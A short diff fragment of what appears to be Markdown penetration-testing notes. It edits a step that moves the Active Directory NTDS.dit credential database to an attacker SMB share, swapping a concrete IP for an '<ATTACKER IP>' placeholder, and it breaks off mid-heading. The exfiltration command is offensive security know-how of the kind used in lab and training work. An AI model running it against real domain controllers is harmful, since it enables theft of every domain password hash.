@@ -77,5 +77,7 @@ cmd.exe /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy2\Windows\NTDS\NTD
 
 #### Transferring `NTDS.dit` to attack host
 ```bash
-cmd.exe /c move C:\NTDS\NTDS.dit \\10.10.15.30\CompData
+cmd.exe /c move C:\NTDS\NTDS.dit \\<ATTACKER IP>\<SMB SHARE NAME>
 ```
+
+#### Extrac
